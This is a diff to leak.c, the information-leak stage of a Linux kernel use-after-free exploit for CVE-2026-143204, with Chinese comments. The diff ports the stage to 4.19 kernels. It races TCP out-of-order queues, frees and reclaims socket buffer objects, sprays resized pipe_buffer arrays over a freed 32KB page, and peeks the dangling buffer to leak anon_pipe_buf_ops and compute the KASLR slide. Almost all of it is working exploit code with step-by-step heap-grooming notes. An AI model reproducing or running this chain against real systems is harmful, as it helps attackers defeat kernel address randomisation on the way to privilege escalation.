@@ -1,24 +1,51 @@
 /* leak.c — CVE-2026-143204 UAF 读路径：pipe_buffer.ops → KASLR
  *
- * 链（V4bel/UAR full_run_leak_stage 移植，nomerge 适配）：
- *   1. aux pair（rx 挂同一热滤波器）：send L(80) 被 BPF 丢弃（FIONREAD=0 验证）。
- *   2. race 造 victim 悬挂 ofo root（V 被 purge，fclone 槽空）。
- *   3. close(q) abortive 后 aux send B(64) —— B 的 fclone skb2 重占 V 槽
- *      （同 cache），victim 悬挂指针现指向 B 的对象。
- *   4. connect(victim, AF_UNSPEC) "natural stale purge" → kfree_skb(B 对象)
- *      → B 对象回 fclone 槽，B head（kmalloc-512）释放。
- *   5. detach 滤波器 → L 重传入队 → consume L(80)。
- *   6. 384 条 pipe 扩容 + write 8193B：bufs 数组（kmalloc 桶可配）重占
- *      B head。
- *   7. MSG_PEEK aux.rx 读悬挂 B 对象：data 残留 = B head = bufs 数组
- *      → 扫 words 找 anon_pipe_buf_ops（nomerge 下不赌 +16 精确对齐）。
- *   8. slide = leaked - UAR_SYM_ANON_PIPE_BUF_OPS，必须 2MB 对齐。
+ * 4.19 链（对应 V4bel/UAR full_run_leak_stage，并按 4.19 tcp_sendmsg
+ * 与 SKB_FRAG_PAGE_ORDER 布局适配）：
+ *   0. 竞态前在 aux pair 上先发 L(80,'L')：aux_rx 热滤波器把 L 丢弃（RET 0），
+ *      L 的发送 skb 留在 aux_tx 的 tcp_rtx_queue（未 ACK）。
+ *   1. race 造 victim 悬挂 ofo root（V 的 skb2 已被 child purge kfree，
+ *      fclone 对象仍被 q 侧 skb1 引用）。
+ *   2. close(q) abortive → 释放 q 写队列 → V 的 fclone 对象回 slab（同 CPU）。
+ *   3. 独立 aux 线程（pin cpu_q）发 B(64,'B')：
+ *        - aux_tx rtx_queue 非空 → first_skb=false → 线性区 0，B 的 64B
+ *          载荷进 current->task_frag 的 order-3（32KB）page fragment，
+ *          offset=0；
+ *        - alloc_skb_fclone 复用 V 的 fclone 对象 → B 的 skb2 地址 = 悬挂指针。
+ *   4. B 的载荷首字节 'B' 被滤波器放行；因 L 未到，B 是乱序包 →
+ *      落 aux_rx 的 out_of_order_queue（rbnode 被写成合法单节点，
+ *      rb_left/rb_right=NULL）而不是 receive_queue。
+ *   5. connect(victim, AF_UNSPEC) → victim 的 stale ofo root 指向的正是
+ *      B skb2；rb_first/rb_next/rb_erase 都在合法 rbnode 上完成 →
+ *      kfree_skb(B skb2)（dataref 2→1，fclone_ref 2→1），不挂死。
+ *   6. 建 384 条 pipe（默认 16 槽，先别 resize）；join aux 发送线程
+ *      （线程退出时 release task_frag 对 order-3 page 的引用）。
+ *   7. detach aux_rx 滤波器 → L 超时重传；aux_rx 收到 L 后 tcp_ofo_queue
+ *      把悬挂的 B skb 移入 receive_queue，并累计 ACK L+B；
+ *      发送侧释放 L/B 的 skb1：B 的 dataref 1→0 → 释放 B head 与
+ *      order-3 page fragment（32KB 整块回 buddy）。aux_rx.receive_queue
+ *      留下指向已释放 fclone 对象内 skb2 的悬挂项（B 载荷在 frag page
+ *      offset 0..63）。
+ *   8. consume L(80)；等 aux_tx unacked==0；把 384 条 pipe resize 到
+ *      128KiB（bufs=32*40=1280B → kmalloc-2048，slab order=3=32KB，
+ *      恰好匹配刚释放的 order-3 page）并写 8193B 填前 3 个 pipe_buffer。
+ *      被释放的 32KB 块成为 kmalloc-2048 slab 页，offset 0 的 pipe_buffer
+ *      数组即覆盖 B 载荷：words[0]=page, words[1]=off/len,
+ *      words[2]=anon_pipe_buf_ops。
+ *   9. MSG_PEEK aux_rx 读悬挂 B 的 64B → words[2] → KASLR slide。
  */
 #include "uar.h"
 #include "zyb419_syms.h"
 #include <linux/filter.h>
+#include <linux/sock_diag.h>
 #include <poll.h>
 #include <sys/resource.h>
+#include <netinet/tcp.h>
+#include <sched.h>
+#include <stdatomic.h>
+#include <stdbool.h>
+#include <time.h>
+#include <limits.h>
 
 #ifndef IP_MINTTL
 #define IP_MINTTL 21
@@ -26,16 +53,36 @@
 #ifndef SO_DETACH_FILTER
 #define SO_DETACH_FILTER 27
 #endif
+#ifndef SO_MEMINFO
+#define SO_MEMINFO 55
+#endif
 
-#define LEAK_LOST_SIZE      80U
+#define LEAK_LOST_LEN       80U
+#define LEAK_B_LEN          64U
 #define LEAK_PIPE_COUNT     384U
-#define LEAK_PIPE_BUFS      12U            /* 12*40=480 → kmalloc-512 */
-#define LEAK_PIPE_SZ        (LEAK_PIPE_BUFS * 4096)
-#define LEAK_PIPE_FILL      8193U
+/* 128KiB pipe ring → bufs=32*40=1280B → kmalloc-2048；4.19 SLUB
+ * (nr_cpu_ids=4/8, min_objects=16) 下 kmalloc-2048 slab order=3 (32KB)，
+ * 与 SKB_FRAG_PAGE_ORDER=get_order(32768)=3 的 page fragment 同阶。 */
+#define LEAK_PIPE_BUFS      32U
+#define LEAK_PIPE_SZ        (LEAK_PIPE_BUFS * 4096)   /* 131072 */
+#define LEAK_PIPE_FILL      8193U  /* 填前 3 个 pipe_buffer（含 bufs[0].ops） */
+#define LEAK_PEEK_LEN       64U
 
 int  g_aux_tx = -1;
 int  g_aux_rx = -1;
 uint64_t g_kaslr_slide = 0;
+
+static uint64_t now_ns(void)
+{
+    struct timespec ts;
+    clock_gettime(CLOCK_MONOTONIC, &ts);
+    return (uint64_t)ts.tv_sec * 1000000000ULL + (uint64_t)ts.tv_nsec;
+}
+
+static uint64_t deadline_ms(unsigned ms)
+{
+    return now_ns() + (uint64_t)ms * 1000000ULL;
+}
 
 /* ---- aux pair：普通 TCP 连接对，rx 挂热滤波器 ---- */
 int uar_make_aux_pair(const struct sock_filter *filter,
@@ -50,24 +97,29 @@ int uar_make_aux_pair(const struct sock_filter *filter,
     socklen_t al = sizeof(addr);
 
     lfd = socket(AF_INET, SOCK_STREAM, 0);
-    if (lfd < 0)
+    if (lfd < 0) {
+        UAR_LOG("aux socket(lfd): %s", strerror(errno));
         return -errno;
+    }
     setsockopt(lfd, SOL_SOCKET, SO_REUSEADDR, &one, sizeof(one));
     if (bind(lfd, (struct sockaddr *)&addr, sizeof(addr)) != 0 ||
         listen(lfd, 1) != 0) {
         int e = errno;
+        UAR_LOG("aux bind/listen: %s", strerror(e));
         close(lfd);
         return -e;
     }
     getsockname(lfd, (struct sockaddr *)&addr, &al);
     tx = socket(AF_INET, SOCK_STREAM, 0);
     if (tx < 0) {
+        UAR_LOG("aux socket(tx): %s", strerror(errno));
         close(lfd);
         return -errno;
     }
     setsockopt(tx, IPPROTO_TCP, TCP_NODELAY, &one, sizeof(one));
     if (connect(tx, (struct sockaddr *)&addr, sizeof(addr)) != 0) {
         int e = errno;
+        UAR_LOG("aux connect(tx): %s", strerror(e));
         close(lfd);
         close(tx);
         return -e;
@@ -75,16 +127,18 @@ int uar_make_aux_pair(const struct sock_filter *filter,
     rx = accept(lfd, NULL, NULL);
     close(lfd);
     if (rx < 0) {
+        UAR_LOG("aux accept: %s", strerror(errno));
         close(tx);
         return -errno;
     }
     setsockopt(rx, IPPROTO_TCP, TCP_NODELAY, &one, sizeof(one));
     struct sock_fprog bpf = {
-        .len = 4096, /* BPF_MAXINSNS，与 fill_ofo_queue 的滤波器一致 */
+        .len = (unsigned short)g_filter_len, /* optmem_max 自适应长度 */
         .filter = (struct sock_filter *)filter,
     };
     if (setsockopt(rx, SOL_SOCKET, SO_ATTACH_FILTER, &bpf, sizeof(bpf)) != 0) {
         int e = errno;
+        UAR_LOG("aux SO_ATTACH_FILTER: %s", strerror(e));
         close(tx);
         close(rx);
         return -e;
@@ -112,27 +166,9 @@ static int send_once(int fd, const void *buf, size_t len)
     }
 }
 
-static int consume_exact(int fd, size_t len)
-{
-    unsigned char buf[256];
-    while (len) {
-        size_t chunk = len < sizeof(buf) ? len : sizeof(buf);
-        ssize_t n = recv(fd, buf, chunk, 0);
-        if (n <= 0) {
-            if (n < 0 && errno == EINTR)
-                continue;
-            return errno ? errno : EIO;
-        }
-        len -= (size_t)n;
-    }
-    return 0;
-}
-
 static int wait_queued(int fd, int want, unsigned timeout_ms, int *queued)
 {
-    uint64_t dl = (uint64_t)timeout_ms * 1000000ULL;
-    struct timespec ts0, ts;
-    clock_gettime(CLOCK_MONOTONIC, &ts0);
+    uint64_t dl = deadline_ms(timeout_ms);
     for (;;) {
         int q = 0;
         if (ioctl(fd, FIONREAD, &q) != 0)
@@ -141,42 +177,154 @@ static int wait_queued(int fd, int want, unsigned timeout_ms, int *queued)
             *queued = q;
             return 0;
         }
-        clock_gettime(CLOCK_MONOTONIC, &ts);
-        uint64_t el = (uint64_t)(ts.tv_sec - ts0.tv_sec) * 1000000000ULL +
-                      (uint64_t)(ts.tv_nsec - ts0.tv_nsec);
-        if (el > dl)
+        if (now_ns() >= dl)
             return ETIMEDOUT;
         struct pollfd p = { .fd = fd, .events = POLLIN };
         poll(&p, 1, 50);
     }
 }
 
-/* ---- pipe spray：bufs 数组重占 B head ---- */
+static int consume_exact(int fd, size_t length)
+{
+    unsigned char buf[LEAK_LOST_LEN];
+    size_t off = 0;
+    if (length > sizeof(buf))
+        return EINVAL;
+    while (off < length) {
+        ssize_t n = recv(fd, buf + off, length - off, MSG_DONTWAIT);
+        if (n > 0) {
+            off += (size_t)n;
+            continue;
+        }
+        if (n < 0 && errno == EINTR)
+            continue;
+        return n < 0 ? errno : ECONNRESET;
+    }
+    return 0;
+}
+
+static int read_rmem(int fd, unsigned *rmem)
+{
+    uint32_t mi[SK_MEMINFO_VARS];
+    socklen_t l = sizeof(mi);
+    memset(mi, 0, sizeof(mi));
+    if (getsockopt(fd, SOL_SOCKET, SO_MEMINFO, mi, &l) != 0)
+        return errno;
+    *rmem = mi[SK_MEMINFO_RMEM_ALLOC];
+    return 0;
+}
+
+/* 等 B 真正进入 aux_rx 接收侧记账（ofo，rmem_alloc>0） */
+static int wait_rmem(int fd, unsigned timeout_ms, unsigned *rmem_out)
+{
+    uint64_t dl = deadline_ms(timeout_ms);
+    unsigned last = 0;
+    for (;;) {
+        int e = read_rmem(fd, &last);
+        if (e)
+            return e;
+        if (last > 0) {
+            *rmem_out = last;
+            return 0;
+        }
+        if (now_ns() >= dl) {
+            *rmem_out = last;
+            return ETIMEDOUT;
+        }
+        usleep(1000);
+    }
+}
+
+static unsigned aux_tx_unacked(void)
+{
+    struct tcp_info ti;
+    socklen_t l = sizeof(ti);
+    if (g_aux_tx < 0)
+        return 9999;
+    memset(&ti, 0, sizeof(ti));
+    if (getsockopt(g_aux_tx, IPPROTO_TCP, TCP_INFO, &ti, &l) != 0)
+        return 9998;
+    return ti.tcpi_unacked;
+}
+
+static int wait_all_acked(unsigned timeout_ms, unsigned *unacked_out)
+{
+    uint64_t dl = deadline_ms(timeout_ms);
+    unsigned u = UINT_MAX;
+    for (;;) {
+        u = aux_tx_unacked();
+        if (u == 0) {
+            *unacked_out = u;
+            return 0;
+        }
+        if (now_ns() >= dl) {
+            *unacked_out = u;
+            return ETIMEDOUT;
+        }
+        usleep(1000);
+    }
+}
+
+/* ---- B 发送线程：独立 task_frag + 同 CPU 复用 V fclone 槽 ---- */
+struct aux_send_arg {
+    atomic_int ready;
+    atomic_int go;
+    atomic_int done;
+    int err;
+    int cpu;
+};
+
+static void *aux_send_thread(void *op)
+{
+    struct aux_send_arg *a = op;
+    unsigned char behind[LEAK_B_LEN];
+
+    uar_pin_cpu(a->cpu);
+    memset(behind, 'B', sizeof(behind));
+    atomic_store(&a->ready, 1);
+    while (!atomic_load(&a->go))
+        sched_yield();
+    int e = send_once(g_aux_tx, behind, sizeof(behind));
+    if (e)
+        a->err = e;
+    atomic_store(&a->done, 1);
+    return NULL;
+}
+
+/* ---- pipe spray：bufs 数组（kmalloc-2048）重占 order-3 frag page ---- */
 static int (*g_pipes)[2];
 static unsigned g_pipes_made;
 
-static int create_and_fill_pipes(void)
+static int create_pipes_only(void)
 {
-    unsigned made = 0, filled = 0;
-    unsigned char *payload = malloc(LEAK_PIPE_FILL);
-    if (!payload)
-        return -1;
-    memset(payload, 'P', LEAK_PIPE_FILL);
-
+    unsigned made = 0;
     g_pipes = calloc(LEAK_PIPE_COUNT, sizeof(*g_pipes));
-    if (!g_pipes) {
-        free(payload);
+    if (!g_pipes)
         return -1;
-    }
     for (unsigned i = 0; i < LEAK_PIPE_COUNT; i++) {
         g_pipes[i][0] = g_pipes[i][1] = -1;
         if (pipe(g_pipes[i]) != 0)
             break;
         made++;
     }
-    for (unsigned i = 0; i < made; i++) {
+    g_pipes_made = made;
+    UAR_LOG("pipes precreated: made=%u", made);
+    return made ? 0 : -1;
+}
+
+static int resize_and_fill_pipes(void)
+{
+    unsigned resized = 0, filled = 0;
+    unsigned char *payload = malloc(LEAK_PIPE_FILL);
+    if (!payload)
+        return -1;
+    memset(payload, 'Q', LEAK_PIPE_FILL);
+    for (unsigned i = 0; i < g_pipes_made; i++) {
         if (fcntl(g_pipes[i][1], F_SETPIPE_SZ, LEAK_PIPE_SZ) != (int)LEAK_PIPE_SZ)
             continue;
+        resized++;
+    }
+    for (unsigned i = 0; i < g_pipes_made; i++) {
         size_t off = 0;
         while (off < LEAK_PIPE_FILL) {
             ssize_t n = write(g_pipes[i][1], payload + off, LEAK_PIPE_FILL - off);
@@ -187,10 +335,9 @@ static int create_and_fill_pipes(void)
         if (off == LEAK_PIPE_FILL)
             filled++;
     }
-    g_pipes_made = made;
     free(payload);
-    UAR_LOG("pipe spray: made=%u filled=%u (bufs=%u x %zuB → kmalloc-512)",
-            made, filled, LEAK_PIPE_BUFS, (size_t)40);
+    UAR_LOG("pipe spray: resized=%u filled=%u (bufs=%u x %zuB → kmalloc-2048)",
+            resized, filled, LEAK_PIPE_BUFS, (size_t)40);
     return filled ? 0 : -1;
 }
 
@@ -212,15 +359,31 @@ static void retire_pipes(void)
 /* 扫 MSG_PEEK 载荷全部 qword，找 anon_pipe_buf_ops 运行时地址 */
 static int scan_leak_payload(int fd, uint64_t *candidate)
 {
-    unsigned char data[LEAK_PIPE_FILL];
+    unsigned char data[LEAK_PEEK_LEN];
     ssize_t n;
     unsigned words;
 
     memset(data, 0, sizeof(data));
+    errno = 0;
     n = recv(fd, data, sizeof(data), MSG_PEEK | MSG_DONTWAIT);
-    if (n < 16)
-        return errno ? errno : ENODATA;
+    if (n < 16) {
+        int e = errno;
+        int qn = -1;
+        ioctl(fd, FIONREAD, &qn);
+        UAR_LOG("scan: recv n=%zd errno=%d(%s) fionread=%d", n, e,
+                strerror(e ? e : 0), qn);
+        return e ? e : ENODATA;
+    }
     words = (unsigned)(n / 8);
+    {
+        uint64_t w0, w1, w2;
+        memcpy(&w0, data, 8);
+        memcpy(&w1, data + 8, 8);
+        memcpy(&w2, data + 16, 8);
+        UAR_LOG("peek n=%zd words[0..2]=%#llx %#llx %#llx", n,
+                (unsigned long long)w0, (unsigned long long)w1,
+                (unsigned long long)w2);
+    }
     for (unsigned i = 0; i < words; i++) {
         uint64_t p;
         memcpy(&p, data + i * 8, 8);
@@ -237,7 +400,6 @@ static int scan_leak_payload(int fd, uint64_t *candidate)
             return 0;
         }
     }
-    /* 兜底：整体上报首 qword 供真机调优 */
     uint64_t first;
     memcpy(&first, data, 8);
     UAR_LOG("leak miss: n=%zd first=0x%llx", n, (unsigned long long)first);
@@ -247,72 +409,115 @@ static int scan_leak_payload(int fd, uint64_t *candidate)
 int uar_leak_kaslr(void)
 {
     struct linger abortive = { .l_onoff = 1, .l_linger = 0 };
-    unsigned char lost[LEAK_LOST_SIZE], behind[64];
+    struct aux_send_arg sa;
+    pthread_t th;
     int queued = 0, err;
+    unsigned rmem = 0, unacked = 0;
     uint64_t candidate = 0;
 
     UAR_LOG("leak 阶段开始（race 悬挂态需已就绪）");
-    if (g_victim_fd < 0 || g_aux_rx < 0) {
-        UAR_LOG("前置未就绪（victim=%d aux_rx=%d）", g_victim_fd, g_aux_rx);
+    uar_pin_cpu(g_race_q_cpu);
+    if (g_victim_fd < 0 || g_aux_rx < 0 || g_aux_tx < 0) {
+        UAR_LOG("前置未就绪（victim=%d aux_tx=%d aux_rx=%d）",
+                g_victim_fd, g_aux_tx, g_aux_rx);
         return -1;
     }
-    memset(lost, 'L', sizeof(lost));
-    memset(behind, 'B', sizeof(behind));
 
-    /* L 已在 race 前由 aux 线程发出并被 BPF 丢弃 —— 本函数做
-     * B 重占 → stale purge → pipe spray → MSG_PEEK 收尾。 */
+    memset(&sa, 0, sizeof(sa));
+    sa.cpu = g_race_q_cpu;
+    if (pthread_create(&th, NULL, aux_send_thread, &sa) != 0) {
+        UAR_LOG("aux 发送线程创建失败");
+        return -1;
+    }
+    while (!atomic_load(&sa.ready))
+        sched_yield();
 
-    /* q abortive close：释放 q 侧，为 B 腾出 fclone 槽 */
+    /* q abortive close：释放 q 写队列（L/V skb1）→ V 的 fclone 回 slab */
     if (g_q_fd >= 0) {
         setsockopt(g_q_fd, SOL_SOCKET, SO_LINGER, &abortive, sizeof(abortive));
         close(g_q_fd);
         g_q_fd = -1;
     }
 
-    /* B(64) 重占 V 槽（fclone 同 cache），victim 悬挂指针 → B 对象 */
-    if (send_once(g_aux_tx, behind, sizeof(behind)) != 0) {
-        UAR_LOG("B 发送失败");
-        return -1;
-    }
+    /* 同 CPU 发 B：fclone 复用 V 槽；B 载荷进 aux 线程 task_frag 的
+     * order-3 page offset 0 */
+    atomic_store(&sa.go, 1);
+    while (!atomic_load(&sa.done))
+        sched_yield();
+    if (sa.err)
+        UAR_LOG("B 发送失败: %s", strerror(sa.err));
+    pthread_join(th, NULL); /* 线程退出 → task_frag put_page(order-3) */
 
-    /* natural stale purge：悬挂树 purge → kfree_skb(B) → B head 释放 */
+    /* B 应作为乱序包进入 aux_rx 的 ofo（rmem_alloc>0，FIONREAD 仍 0） */
+    err = wait_rmem(g_aux_rx, 1500, &rmem);
+    ioctl(g_aux_rx, FIONREAD, &queued);
+    UAR_LOG("B/OOO 状态: rmem=%u fionread=%d aux_tx.unacked=%u (wait=%d)",
+            rmem, queued, aux_tx_unacked(), err);
+
+    /* natural stale purge：victim 悬挂 ofo root = B skb2（rbnode 合法） */
     {
         struct sockaddr unspec = { .sa_family = AF_UNSPEC };
         if (connect(g_victim_fd, &unspec, sizeof(unspec)) != 0)
             UAR_LOG("stale purge connect: %s（继续）", strerror(errno));
     }
+    UAR_LOG("stale purge 完成（B skb2 已释放，aux_rx.ofo 仍悬挂引用）");
 
-    /* detach 滤波器 → L 重传入队 */
-    {
-        int dummy = 0;
-        setsockopt(g_aux_rx, SOL_SOCKET, SO_DETACH_FILTER, &dummy, sizeof(dummy));
-    }
-    err = wait_queued(g_aux_rx, (int)(LEAK_LOST_SIZE + 64), 5000, &queued);
-    if (err) {
-        UAR_LOG("L/B 重传等待失败: %d", err);
+    /* 先建 pipe（默认 16 槽 = kmalloc-1024，早于 B head 释放） */
+    if (create_pipes_only() < 0) {
+        UAR_LOG("pipe 预创建失败");
         return -1;
     }
 
-    /* RST shield */
+    /* detach 滤波器 → L 超时重传进接收队列，tcp_ofo_queue 把悬挂 B
+     * 移到 receive_queue 并累计 ACK */
+    {
+        int zero = 0;
+        if (setsockopt(g_aux_rx, SOL_SOCKET, SO_DETACH_FILTER, &zero,
+                       sizeof(zero)) != 0)
+            UAR_LOG("detach filter: %s", strerror(errno));
+    }
+    err = wait_queued(g_aux_rx, (int)(LEAK_LOST_LEN + LEAK_B_LEN), 6000,
+                      &queued);
+    UAR_LOG("L 重传入队: queued=%d wait=%d unacked=%u", queued, err,
+            aux_tx_unacked());
+    if (err) {
+        UAR_LOG("等待 L 重传失败");
+        retire_pipes();
+        return -1;
+    }
+
+    /* RST shield（沿用上游） */
     {
         int ttl = 200;
         setsockopt(g_aux_rx, IPPROTO_IP, IP_MINTTL, &ttl, sizeof(ttl));
     }
 
-    /* 消费 L(80)：L 对象+head 正常释放 */
-    err = consume_exact(g_aux_rx, LEAK_LOST_SIZE);
+    /* 消费 L(80)，把读位置推进到 B */
+    err = consume_exact(g_aux_rx, LEAK_LOST_LEN);
     if (err) {
-        UAR_LOG("L 消费失败: %d", err);
+        UAR_LOG("consume L 失败: %d", err);
+        retire_pipes();
         return -1;
     }
 
-    /* pipe spray：bufs 重占 B head */
-    if (create_and_fill_pipes() < 0) {
-        UAR_LOG("pipe spray 失败");
+    /* 等 L/B 累计 ACK：B skb1 释放 → dataref 1→0 → B 的 order-3
+     * page fragment 整块回 buddy */
+    err = wait_all_acked(3000, &unacked);
+    UAR_LOG("累计 ACK 等待: unacked=%u wait=%d", unacked, err);
+    if (err) {
+        UAR_LOG("等待 ACK 失败");
+        retire_pipes();
         return -1;
     }
 
-    /* MSG_PEEK 读悬挂 B：data 残留 = B head = bufs */
+    /* resize 到 128KiB（kmalloc-2048, order-3 slab）并写 8193B 填 bufs */
+    if (resize_and_fill_pipes() < 0) {
+        UAR_LOG("pipe resize/fill 失败");
+        retire_pipes();
+        return -1;
+    }
+
+    /* MSG_PEEK 读悬挂 B：frag page offset 0 → pipe_buffer[0].ops */
     err = scan_leak_payload(g_aux_rx, &candidate);
     retire_pipes();
     if (err) {
